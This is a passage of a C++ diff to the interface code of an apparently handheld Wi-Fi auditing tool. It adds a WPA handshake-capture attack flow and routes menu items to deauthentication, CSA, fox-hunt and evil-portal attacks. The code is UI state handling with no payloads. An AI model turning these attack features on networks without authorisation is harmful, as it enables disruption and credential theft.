+    if (wifi_view_ == 24) {
+        if (handshake_cursor_ + 1 < handshake_targets_.size() + 2) ++handshake_cursor_;
+        publish_wifi_scan(); return;
+    }
+    if (wifi_view_ == 25) { request_handshake_switch(1); return; }
     if (wifi_view_ == 11) { if (pineapple_cursor_ + 1 < pineapple_items_.size()) ++pineapple_cursor_; publish_wifi_scan(); return; }
     if (wifi_view_ == 12) { if (pineapple_action_cursor_ < 3) ++pineapple_action_cursor_; publish_wifi_scan(); return; }
     if (wifi_view_ == 15) { if (wifi_feed_offset_) --wifi_feed_offset_; publish_wifi_scan(); return; }
@@ -4391,7 +5123,7 @@ void BaseViewModel::next_wifi_scan_page() {
     if (wifi_view_ == 7) { if (raw_feed_offset_) --raw_feed_offset_; publish_wifi_scan(); return; }
     if (wifi_view_ == 6) { if (wifi_feed_offset_) --wifi_feed_offset_; publish_wifi_scan(); return; }
     if (wifi_view_ == 4 || wifi_view_ == 5) {
-        if (wifi_operation_index_ + 1 < (wifi_view_ == 4 ? 8u : 5u)) ++wifi_operation_index_;
+        if (wifi_operation_index_ + 1 < (wifi_view_ == 4 ? static_cast<std::size_t>(ApOperation::Count) : 5u)) ++wifi_operation_index_;
         publish_wifi_scan(); return;
     }
     auto& index = wifi_view_ == 2 || wifi_view_ == 3 ? wifi_client_index_ : wifi_scan_detail_index_;
@@ -4480,6 +5212,14 @@ void BaseViewModel::toggle_wifi_scan_details() {
         publish_wifi_scan(); return;
     }
     if (wifi_view_ == 18) { execute_deauth(); return; }
+    if (wifi_view_ == 24) {
+        if (handshake_cursor_ < handshake_targets_.size())
+            handshake_selected_[handshake_cursor_] = !handshake_selected_[handshake_cursor_];
+        else prepare_handshake(handshake_cursor_ == handshake_targets_.size() + 1);
+        if (wifi_view_ == 24) publish_wifi_scan();
+        return;
+    }
+    if (wifi_view_ == 25) { execute_handshake(); return; }
     if (wifi_view_ == 11) {
         if (pineapple_cursor_ < pineapple_items_.size()) { wifi_view_ = 12; pineapple_action_cursor_ = 0; }
         publish_wifi_scan(); return;
@@ -4549,11 +5289,12 @@ void BaseViewModel::toggle_wifi_scan_details() {
     if (wifi_networks_.empty() || (wifi_view_ == 0 && wifi_visible_indices().empty())) return;
     if (wifi_view_ == 0) { wifi_view_ = 4; wifi_operation_index_ = 0; }
     else if (wifi_view_ == 4) {
-        if ((wifi_operation_index_ == 2 || wifi_operation_index_ == 6) &&
+        if ((wifi_operation_index_ == static_cast<std::size_t>(ApOperation::Traffic) ||
+             wifi_operation_index_ == static_cast<std::size_t>(ApOperation::Fox)) &&
             !resume_wifi_capture_for_target(4)) { publish_wifi_scan(); return; }
-        if (wifi_operation_index_ == 0) { wifi_view_ = 1; wifi_info_tab_ = 0; }
-        else if (wifi_operation_index_ == 1) { wifi_view_ = 2; wifi_client_index_ = 0; }
-        else if (wifi_operation_index_ == 2) {
+        if (wifi_operation_index_ == static_cast<std::size_t>(ApOperation::Information)) { wifi_view_ = 1; wifi_info_tab_ = 0; }
+        else if (wifi_operation_index_ == static_cast<std::size_t>(ApOperation::Clients)) { wifi_view_ = 2; wifi_client_index_ = 0; }
+        else if (wifi_operation_index_ == static_cast<std::size_t>(ApOperation::Traffic)) {
             const auto mhz = wifi_networks_[wifi_scan_detail_index_].frequency_mhz;
             if (pcap_capture_.active() && pcap_capture_.filter().scope != platform::pcap::Scope::All &&
                 pcap_capture_.filter().frequency_mhz != mhz) {
@@ -4570,10 +5311,11 @@ void BaseViewModel::toggle_wifi_scan_details() {
             wifi_feed_station_ = false; wifi_feed_frames_.clear(); wifi_feed_count_ = 0; wifi_feed_offset_ = 0;
             wifi_view_ = 6;
         }
-        else if (wifi_operation_index_ == 3) open_deauth_targets();
-        else if (wifi_operation_index_ == 4) prepare_csa_target();
-        else if (wifi_operation_index_ == 6) begin_wifi_fox_hunt(false);
-        else if (wifi_operation_index_ == 7) show_evil_portal_page(wifi_scan_detail_index_);
+        else if (wifi_operation_index_ == static_cast<std::size_t>(ApOperation::Deauth)) open_deauth_targets();
+        else if (wifi_operation_index_ == static_cast<std::size_t>(ApOperation::Csa)) prepare_csa_target();
+        else if (wifi_operation_index_ == static_cast<std::size_t>(ApOperation::Handshake)) open_handshake_targets();
+        else if (wifi_operation_index_ == static_cast<std::size_t>(ApOperation::Fox)) begin_wifi_fox_hunt(false);
+        else if (wifi_operation_index_ == static_cast<std::size_t>(ApOperation::EvilPortal)) show_evil_portal_page(wifi_scan_detail_index_);
     } else if (wifi_view_ == 2 && !wifi_networks_[wifi_scan_detail_index_].clients.empty()) {
         station_global_action_ = false;
         wifi_view_ = 5; wifi_operation_index_ = 0;
@@ -4623,6 +5365,9 @@ void BaseViewModel::wifi_back() {
     if (wifi_view_ == 17) { wifi_view_ = deauth_entry_ ? 16 : 4; publish_wifi_scan(); return; }
     if (wifi_view_ == 18 && attack_kind_ == AttackKind::Deauth) { request_attack_stop("Stopped by user"); return; }
     if (wifi_view_ == 18) { wifi_view_ = deauth_from_station_ ? 5 : 17; publish_wifi_scan(); return; }
+    if (wifi_view_ == 24) { wifi_view_ = 4; publish_wifi_scan(); return; }
+    if (wifi_view_ == 25 && attack_kind_ == AttackKind::Handshake) { request_attack_stop("Stopped by user"); return; }
+    if (wifi_view_ == 25) { wifi_view_ = handshake_finished_ ? 4 : 24; publish_wifi_scan(); return; }
     if (wifi_view_ == 11) { show_dashboard_page(); return; }
     if (wifi_view_ == 12) { wifi_view_ = 11; publish_wifi_scan(); return; }
     if (wifi_view_ == 13 || wifi_view_ == 14 || wifi_view_ == 15) {
@@ -4669,8 +5414,7 @@ bool BaseViewModel::begin_wifi_fox_hunt(bool station) {
     fox_vendor_ = station ? client.vendor : ap.vendor;
     wifi_feed_station_ = station;
     wifi_view_ = 10;
-    wifi_scan_error_.clear();
-    wifi_hop_tick_ = 0;
+    wifi_scan_error_.clear();    wifi_hop_tick_ = 0;
     wifi_tune_failed_frequency_ = 0;
     fox_ui_tick_ = lv_tick_get();
     advance_wifi_channel();
@@ -4863,11 +5607,19 @@ void BaseViewModel::choose_upload_policy() {
     }
 }
 
-void BaseViewModel::request_quit() { request_attack_stop("Application shutdown"); quit_requested_subject_.set(true); }
+void BaseViewModel::request_quit() {
+    if (attack_kind_ != AttackKind::None) {
+        quit_after_attack_ = true;
+        request_attack_stop("Application shutdown");
+        return;
+    }
+    quit_requested_subject_.set(true);
+}
 
 void BaseViewModel::wifi_scan_timer_cb(lv_timer_t* timer) {
     auto* self = static_cast<BaseViewModel*>(lv_timer_get_user_data(timer));
     if (self) {
+        self->apply_pending_monitor_reconcile();
         if (self->evil_portal_session_.active()) {
             const auto events = self->evil_portal_session_.poll();
             for (const auto& event : events) {
@@ -5174,41 +5926,54 @@ void BaseViewModel::wifi_scan_timer_cb(lv_timer_t* timer) {
         self->idle_display();
         if (self->monitor_restore_job_.valid() &&
             self->monitor_restore_job_.wait_for(std::chrono::seconds(0)) == std::future_status::ready) {
-            for (const auto& id : self->monitor_restore_job_.get())
-                self->active_monitor_ids_.insert(id);
+            auto restored = self->monitor_restore_job_.get();
+            for (const auto& id : restored.started) self->active_monitor_ids_.insert(id);
+            if (!restored.adapters.empty()) self->adapters_ = std::move(restored.adapters);
             const auto& selected_id = self->model_.selected_adapter_id();
             self->monitor_owner_ = self->active_monitor_ids_.count(selected_id) ? selected_id : "";
-            self->refresh_adapters();
-            if (self->active_monitor_ids_.size() < self->model_.monitor_preferences().size()) {
-                self->adapter_error_ = "Some saved monitors were unavailable or busy";
-                self->publish_adapter_detail();
-            }
+            if (!restored.message.empty()) self->adapter_error_ = std::move(restored.message);
+            self->publish_adapter_detail();
         }
         if (self->monitor_job_.valid()) {
             if (self->monitor_job_.wait_for(std::chrono::seconds(0)) == std::future_status::ready) {
-                const auto message = self->monitor_job_.get();
-                self->refresh_pending_monitor_status();
-                const auto selected = std::find_if(self->adapters_.begin(), self->adapters_.end(), [&](const auto& adapter) {
-                    return adapter.interface_name == self->monitor_pending_name_;
-                });
-                const bool confirmed = selected != self->adapters_.end() &&
-                    selected->monitor_status == (message == "Monitor on" ? "On" : "Off");
-                if (message == "Monitor on") {
+                auto completed = self->monitor_job_.get();
+                const auto health = self->monitor_session_for(self->monitor_pending_id_).health();
+                const bool confirmed = completed.confirmed &&
+                    platform::monitor_generation_current(completed.generation, health.generation);
+                if (confirmed && !completed.adapter.stable_id.empty()) {
+                    const auto cached = std::find_if(self->adapters_.begin(), self->adapters_.end(), [&](const auto& item) {
+                        return item.stable_id == completed.adapter.stable_id;
+                    });
+                    if (cached != self->adapters_.end()) {
+                        completed.adapter.frequencies = cached->frequencies;
+                        completed.adapter.bands = cached->bands;
+                        completed.adapter.monitor_mode = cached->monitor_mode;
+                        completed.adapter.capability_note = cached->capability_note;
+                        *cached = completed.adapter;
+                    }
+                }
+                if (completed.message == "Monitor on" && confirmed) {
                     self->active_monitor_ids_.insert(self->monitor_pending_id_);
                     if (!self->model_.set_monitor_preference(self->monitor_pending_id_, true))
                         self->adapter_error_ = "Monitor on; preference not saved";
-                } else if (message == "Monitor off") {
+                } else if (completed.message == "Monitor off" && confirmed) {
                     self->active_monitor_ids_.erase(self->monitor_pending_id_);
                     if (!self->model_.set_monitor_preference(self->monitor_pending_id_, false))
                         self->adapter_error_ = "Monitor off; preference not saved";
+                } else if (!confirmed) {
+                    self->active_monitor_ids_.erase(self->monitor_pending_id_);
+                    if (self->monitor_owner_ == self->monitor_pending_id_) self->monitor_owner_.clear();
                 }
                 self->monitor_owner_ = self->active_monitor_ids_.count(self->model_.selected_adapter_id()) ?
                     self->model_.selected_adapter_id() : "";
                 self->monitor_pending_name_.clear();
+                self->monitor_pending_ifindex_.clear();
                 self->monitor_pending_id_.clear();
                 if (self->adapter_error_.find("preference not saved") == std::string::npos)
-                    self->adapter_error_ = message == "Monitor on" && !confirmed ? "Monitor mode unconfirmed" :
-                        message == "Monitor off" && !confirmed ? "Check adapter restore" : message;
+                    self->adapter_error_ = completed.message == "Monitor on" && !confirmed ?
+                        "Monitor start discarded: adapter identity changed or helper died" :
+                        completed.message == "Monitor off" && !confirmed ?
+                        "Monitor stop unconfirmed after adapter recreation" : completed.message;
                 self->publish_adapter_detail();
             } else if (!self->monitor_status_tick_ || lv_tick_elaps(self->monitor_status_tick_) >= 500) {
                 self->monitor_status_tick_ = lv_tick_get();
@@ -5222,6 +5987,10 @@ void BaseViewModel::wifi_scan_timer_cb(lv_timer_t* timer) {
         if (!pcap_error.empty()) {
             self->pcap_status_.set("PCAP!");
             self->pcap_message_ = pcap_error;
+            if (self->attack_kind_ == AttackKind::Handshake) {
+                self->request_attack_stop("PCAP failure: " + pcap_error);
+                self->attack_terminal_state_ = AttackState::Error;
+            }
             self->refresh_pcap_files();
         }
         if (self->wifi_capture_failed_.exchange(false)) {
